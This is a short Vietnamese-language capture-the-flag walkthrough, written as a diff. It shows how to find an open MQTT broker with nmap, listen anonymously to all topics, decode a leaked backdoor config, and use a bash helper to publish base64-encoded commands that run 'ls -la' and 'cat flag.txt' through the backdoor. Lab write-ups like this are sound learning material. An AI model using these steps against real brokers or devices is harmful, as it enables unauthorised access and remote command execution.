@@ -1,0 +1,26 @@
+MQTT mosquitto 
+Dung client de listen  doi voi  publish da dang ki
+Dung nmap de scan thi thay port 1883 dang mo
+sudo apt install mosquitto-clients
+Sau do mosquitto_sub -h <IP> -p 1883 -t '#' -v
+# de listen tat ca ( do mosquitto_sub dang de anonymous access)
+O day co 4 topic dang chay 
+kitchen/toaster: {"id":13123612284082620777,"in_use":false,"temperature":147.57274,"toast_time":235}
+patio/lights: {"id":18445345308394364316,"color":"WHITE","status":"ON"}
+livingroom/speaker: {"id":14109884568732676798,"gain":58}
+storage/thermostat: {"id":10599237657516309701,"temperature":24.248976}
+Sau 1 thoi gian listen thi duoc 1 doan du lieu config da base64 encode, decode thi duoc 
+config  {"id":"cdd1b1c0-1c40-4b0f-8e22-61b357548b7d","registered_commands":["HELP","CMD","SYS"],"pub_topic":"U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub","sub_topic":"XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub"}
+Chay help de lay format du lieu Format: base64({"id": "<backdoor id>", "cmd": "<command>", "arg": "<argument>"})
+=> Can dung song song 2 terminal , 1 de gui lenh va 1 de listen ket qua tra ve
+Nghe o pub_topic:
+mosquitto_sub -h <IP> -p 1883 -t 'U4vyqNlQtf/0vozmaZyLT/15H9TF6CHg/pub' -v
+terminal con lai chay lenh de reuse(cho gon) : 
+send() {
+  local json="{\"id\": \"cdd1b1c0-1c40-4b0f-8e22-61b357548b7d\", \"cmd\": \"$1\", \"arg\": \"$2\"}"
+  echo -n "$json" | base64 -w0 | \
+  xargs -I{} mosquitto_pub -h <IP> -p 1883 -t 'XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub' -m {}
+}
+Roi command 
+send CMD "ls -la"
+send CMD "cat flag.txt"
